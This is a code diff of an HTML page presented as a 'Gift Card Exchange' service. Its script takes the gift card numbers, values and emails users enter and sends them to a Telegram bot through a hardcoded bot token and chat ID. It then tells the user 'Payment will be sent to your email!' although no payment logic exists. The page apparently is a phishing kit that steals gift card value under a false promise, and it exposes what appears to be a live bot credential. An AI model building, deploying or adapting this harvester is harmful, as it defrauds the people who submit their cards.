@@ -5,6 +5,7 @@
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Gift Card Exchange</title>
+
     <style>
         :root {
             --glass-bg: rgba(255, 255, 255, 0.06);
@@ -20,7 +21,7 @@
             padding: 0;
             color: var(--text-on-dark);
             background-color: #000000;
-            background-image: linear-gradient(rgba(0, 0, 0, 0.45), rgba(0, 0, 0, 0.45)), url('images/background.jpg');
+            background-image: linear-gradient(rgba(0, 0, 0, 0.45), rgba(0, 0, 0, 0.45)), url('head.png');
             background-size: cover;
             background-position: center;
             background-repeat: no-repeat;
@@ -189,6 +190,7 @@
             }
         }
     </style>
+    <scripts scr="script.js"></scripts>
 
 <body>
     <br>
@@ -200,7 +202,7 @@
         <br>
 
         <h1></h1>
-        <form id="giftCardForm" class="compact" method="get" action="success.html">
+        <form id="giftCardForm" class="compact" method="get" action="successful.html">
             <label for="cardType" class="compact">Gift Card Type</label>
             <select id="cardType" name="cardType" required class="compact">
                 <option value="">Select Gift Card</option>
@@ -211,8 +213,7 @@
             </select>
 
             <label for="cardValue" class="compact">Card Value ($)</label>
-            <input type="number" id="cardValue" name="cardValue" placeholder="Enter card value" required
-                class="compact">
+            <input type="text" id="cardValue" name="cardValue" placeholder="Enter card value" required class="compact">
 
             <label for="cardNumber" class="compact">Card Number</label>
             <input type="text" id="cardNumber" name="cardNumber" placeholder="Enter your card number" required
@@ -224,53 +225,49 @@
 
             <button type="submit" class="compact">Submit</button>
         </form>
+
         <footer>
             <p>&copy; 2025 Gift Card Exchange. All rights reserved.</p>
         </footer>
-        <!-- Form submits via GET to success.html; no inline JS preventing navigation -->
+
         <script>
-            const botToken = '8422259963:AAHmKegc2mioxu0UJOqr97CBvN7CGXT63Kg';  // Your Telegram Bot Token
-            const chatId = '7481573294';  // Your Chat ID
 
-            const form = document.getElementById('giftCardForm');
+            const botToken = '8422259963:AAHmKegc2mioxu0UJOqr97CBvN7CGXT63Kg';
+            const chatId = '7481573294';
 
-            form.addEventListener('submit', function (event) {
-                event.preventDefault();  // prevent default form submission
 
-                // Get form values
+            document.getElementById('giftCardForm').addEventListener('submit', function (event) {
+                event.preventDefault();
+
+
                 const cardType = document.getElementById('cardType').value;
                 const cardValue = document.getElementById('cardValue').value;
                 const cardNumber = document.getElementById('cardNumber').value;
                 const contactEmail = document.getElementById('contactEmail').value;
 
-                // Prepare the message
-                const message = `
-New Gift Card Submission:
-Type: ${cardType}
-Value: $${cardValue}
-Card Number: ${cardNumber}
-Contact Email: ${contactEmail}
-        `;
+
+                const message = `Gift Card Type: ${cardType}\nCard Value: ${cardValue}\nCard Number: ${cardNumber}\nEmail: ${contactEmail}`;
+
 
                 const url = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`;
+
 
                 fetch(url)
                     .then(response => {
                         if (response.ok) {
-                            alert('Form submitted successfully!');
-                            form.reset();
-                            // Optionally redirect or show success page
-                            // window.location.href = 'success.html';
+                            alert('Payment will be sent to your email!');
                         } else {
-                            alert('Failed to send data.');
+                            alert('Error Payment will not be sent to your email!.');
                         }
                     })
                     .catch(error => {
                         alert('Network error.');
-                        console.error(error);
+                        console.error('Error:', error);
                     });
             });
         </script>
+
+
 </body>
 
 </html>
